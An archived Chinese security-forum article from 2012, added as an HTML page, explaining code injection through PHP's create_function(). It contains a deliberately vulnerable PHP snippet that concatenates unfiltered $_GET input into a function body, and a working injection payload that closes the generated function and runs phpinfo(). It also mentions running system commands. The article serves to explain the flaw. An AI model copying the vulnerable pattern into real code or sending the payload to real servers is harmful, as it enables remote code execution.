@@ -1,0 +1,171 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>PHP create_function()注入命令执行漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>PHP create_function()注入命令执行漏洞</h1>
+
+<div class="meta">
+
+作者：winxwin
+
+<br>
+
+发布时间：2012-09-16 21:39:13
+
+<br>
+
+浏览：7296
+
+&nbsp;&nbsp;
+
+评论：17
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">PHP create_function()注入命令执行漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-09-16 21:39:13</span>
+<span class="meta_comments"><a href="articles-20774.html#comments">17</a></span>
+                        <span class="meta_author"><a href="members-profile-5944.html" title="winxwin" rel="author" class="article-meta-data"><i class="fa fa-user"></i>winxwin</a></span>
+                        <span class="meta_eyes">7296</span>
+                        <span class="meta_thumbs_up">3</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">在PHP中使用create_function()创建匿名函数，如果没有严格对参数传递进行过滤，攻击者可以构造特殊字符串传递给create_function()执行任意命令。<br>
+以如下代码为例：<br>
+&lt;?php<br>
+//how to exp this code<br>
+$sort_by=$_GET['sort_by'];<br>
+$sorter='strnatcasecmp';<br>
+$databases=array('test','test');<br>
+$sort_function = '&nbsp;&nbsp;return 1 * ' . $sorter . '($a["' . $sort_by . '"], $b["' . $sort_by . '"]);';<br>
+usort($databases, create_function('$a, $b', $sort_function));<br>
+?&gt;<br>
+代码中$sort_by直接用$_GET取值未做过滤，create_function()中的函数体部分$sort_function只是简单的字符串拼接，利用注入将我们的代码写进去。<br>
+这里我们首先测试将phpinfo();注入到create_function()的函数体部分$sort_function中。<br>
+保存以上代码为func.php，然后提交func.php?sort_by="]);}phpinfo();/*执行结果如图所示：<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1209/1209162135feded56c66ce49fb.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1209/1209162135feded56c66ce49fb.jpg" class="size-full visible animated" width="480px"></a></div><br>
+如图所示phpinfo()函数执行了。<br>
+在具体分析细节之前，先说一下create_function()。<br>
+create_function返回一个字符串的函数名, 这个函数名的格式是:<br>
+"\000_lambda_" . count(anonymous_functions)++&nbsp;&nbsp;<br>
+我们来看看create_function的实现步骤：<br>
+1. 获取参数, 函数体;<br>
+2. 拼凑一个"function __lambda_func (参数) { 函数体;} "的字符串;<br>
+3. eval;<br>
+4. 通过__lambda_func在函数表中找到eval后得到的函数体, 找不到就出错;<br>
+5. 定义一个函数名:"\000_lambda_" . count(anonymous_functions)++;<br>
+6. 用新的函数名替换__lambda_func;<br>
+7. 返回新的函数。<br>
+实际上，create_functions是一个ZEND_FUNCTION,它被定义在<br>
+./Zend/zend_builtin_functions.c中。<br>
+eval_code = (char *) emalloc(eval_code_length);<br>
+sprintf(eval_code, "function " LAMBDA_TEMP_FUNCNAME "(%s){%s}", Z_STRVAL_PP(z_function_args), Z_STRVAL_PP(z_function_code));<br>
+eval_name = zend_make_compiled_string_description("runtime-created function" TSRMLS_CC);<br>
+retval = zend_eval_string(eval_code, NULL, eval_name TSRMLS_CC);<br>
+可以看到这里只是简单利用zend_eval_string来生成匿名函数，此处"function " LAMBDA_TEMP_FUNCNAME "(%s){%s}"，我们可以控制函数主体部分闭合前面的“{”，后面跟上我们的phpinfo()函数，将提交的参数sort_by="]);}phpinfo();/*放到函数中去，如图所示：<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1209/12091621372a062547e9c66062.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1209/12091621372a062547e9c66062.jpg" class="size-full visible animated" width="480px"></a></div><br>
+可以看到提交sort_by参数中的“}”闭合生成的匿名函数的“{”，所以这里的phpinfo()会被zend_eval_string执行。<br>
+测试执行系统命令，如下所示：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1209/12091621384f71e026530e5259.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1209/12091621384f71e026530e5259.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1209/12091621383d11cc200d5d8194.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1209/12091621383d11cc200d5d8194.jpg" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/59/44_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5944.html"><span>winxwin</span></a><span class="posts">8篇文章</span><span class="posts">38篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
